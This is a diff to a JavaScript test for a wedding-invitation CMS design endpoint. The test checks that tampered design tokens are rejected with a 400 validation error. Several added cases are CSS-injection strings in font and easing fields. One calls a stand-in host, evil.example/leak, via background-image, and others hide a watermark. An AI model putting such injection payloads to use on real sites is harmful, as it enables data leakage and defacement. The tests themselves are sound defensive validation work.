@@ -476,6 +476,72 @@ it('couple CMS and design routes require JWT and reject malformed or tampered pa
     { tokens: { ...tokens, schema_version: '2.0.0' } },
     { tokens: { ...tokens, sections_order: ['cover', 'cover'] } },
     { tokens: { ...tokens, sections_order: ['cover', 'music'] } },
+    {
+      tokens: {
+        ...tokens,
+        typography: {
+          ...tokens.typography,
+          heading_family:
+            'Playfair Display; } body { background-image: url(https://evil.example/leak); } /*',
+        },
+      },
+    },
+    {
+      tokens: {
+        ...tokens,
+        typography: {
+          ...tokens.typography,
+          body_family: 'Inter; } .watermark { display: none !important; } /*',
+        },
+      },
+    },
+    {
+      tokens: {
+        ...tokens,
+        typography: { ...tokens.typography, preset_id: 'serif; }' },
+      },
+    },
+    {
+      tokens: {
+        ...tokens,
+        motion: {
+          ...tokens.motion,
+          easing: 'ease; } .watermark { opacity: 0 !important; } /*',
+        },
+      },
+    },
+    {
+      tokens: {
+        ...tokens,
+        palette: {
+          ...tokens.palette,
+          background: '#FFFFFF',
+          surface: '#FFFFFF',
+          primary: '#FFFFFF',
+          accent: '#FFFFFF',
+          text_primary: '#FFFFFF',
+          text_muted: '#FFFFFF',
+          contrast: {
+            text_on_background: 21,
+            text_on_surface: 21,
+            accent_on_background: 21,
+            wcag_level: 'AAA',
+          },
+        },
+      },
+    },
+    {
+      tokens: {
+        ...tokens,
+        palette: { ...tokens.palette, background: '#GGGGGG' },
+      },
+    },
+    {
+      tokens: {
+        ...tokens,
+        palette: { ...tokens.palette, text_primary: 'rgb(0,0,0)' },
+      },
+    },
   ]) {
     const res = await app.inject({
       method: 'PATCH',
@@ -484,7 +550,28 @@ it('couple CMS and design routes require JWT and reject malformed or tampered pa
       payload: invalid,
     });
     expect(res.statusCode).toBe(400);
+    expect(res.json().error.code).toBe('VAL_4001');
   }
+
+  vi.spyOn(db.invitationDesign, 'findFirst').mockResolvedValueOnce({ id: randomUUID() } as never);
+  vi.spyOn(db.eventConfig, 'findUnique').mockResolvedValueOnce({ theme_config: {} } as never);
+  vi.spyOn(db.invitationSection, 'findMany').mockResolvedValueOnce([
+    { section_type: 'cover' },
+    { section_type: 'bride_groom' },
+    { section_type: 'story' },
+    { section_type: 'akad_resepsi' },
+    { section_type: 'gallery' },
+    { section_type: 'rsvp' },
+    { section_type: 'closing' },
+  ] as never);
+  const mismatch = await app.inject({
+    method: 'PATCH',
+    url: baseEvent + '/design',
+    headers,
+    payload: { tokens: { ...tokens, sections_order: ['cover', 'gift', 'messages'] } },
+  });
+  expect(mismatch.statusCode).toBe(400);
+  expect(mismatch.json().error.code).toBe('VAL_4001');
   expect(updateDesignSpy).not.toHaveBeenCalled();
   expect(updateConfigSpy).not.toHaveBeenCalled();
 });
